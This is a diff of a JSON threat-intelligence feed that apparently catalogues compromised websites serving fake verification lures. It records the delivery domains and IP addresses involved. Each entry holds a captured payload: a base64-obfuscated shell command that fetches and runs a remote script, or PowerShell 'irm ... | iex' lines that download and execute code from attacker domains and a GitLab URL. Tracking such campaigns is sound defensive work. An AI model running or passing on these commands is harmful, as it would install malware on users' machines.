@@ -1,5 +1,44 @@
 [
   {
+    "UrlDomain": "dvisionbuilders.unaux.com",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "185.27.134.33"
+    ],
+    "Related": [],
+    "Payload": "_939b=325892485e;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC83MGM4Zjk3NWNhMDM2YTYxYzVjODJjZTRmMjQwODNkMjU5MDU2YTM0MGVlNWQ4MjcxMThjZjkwMzU3NmQ3OTg3Jyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxfdc9dv014y0omli5bhglxo",
+    "ScannedAt": "2026-12-09T00:07:06.509000+00:00"
+  },
+  {
+    "UrlDomain": "syrianeds.org",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/2e229d5148cdda2f"
+    ],
+    "IP": [
+      "162.241.27.245"
+    ],
+    "Related": [
+      {
+        "Value": "https://cloflare-codes.beer/api.php?s=9ae414640fb40d84df142ee4b271dfe642ae51ff6125f1ae",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'cloflare-codes.beer/2e229d5148cdda2f'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/2e229d5148cdda2f"
+    ],
+    "ReportId": "cmxfd8wo801470omlemkwcqw1",
+    "ScannedAt": "2026-12-09T00:04:30.194000+00:00"
+  },
+  {
     "UrlDomain": "mediaanimal.tv",
     "DeliveryUrl": [
       "cloflare-codes.beer"
@@ -9729,71 +9768,5 @@
     ],
     "ReportId": "cmx2k63k90l6e0omlimrnh8ww",
     "ScannedAt": "2026-11-30T00:57:16.245000+00:00"
-  },
-  {
-    "UrlDomain": "intuitiveuae.org",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "72.60.218.221"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/45553376c9681e4e",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=add3164684f61d651fbec01a02f605ce6eb0fcb89f2a5c9a&amp;_v=29933299",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/45553376c9681e4e'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/45553376c9681e4e"
-    ],
-    "ReportId": "cmx2itw080jug0omlr5vpdh07",
-    "ScannedAt": "2026-11-30T00:19:46.933000+00:00"
-  },
-  {
-    "UrlDomain": "zofia.co.za",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "197.221.14.63"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
-    ],
-    "ReportId": "cmx2iqjhj0jod0oml7rjigsyi",
-    "ScannedAt": "2026-11-30T00:17:10.756000+00:00"
-  },
-  {
-    "UrlDomain": "performanceadvisorygroup.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "50.87.197.86"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
-    ],
-    "ReportId": "cmx2ildup0jfe0omlyunrstiu",
-    "ScannedAt": "2026-11-30T00:13:10.155000+00:00"
   }
 ]
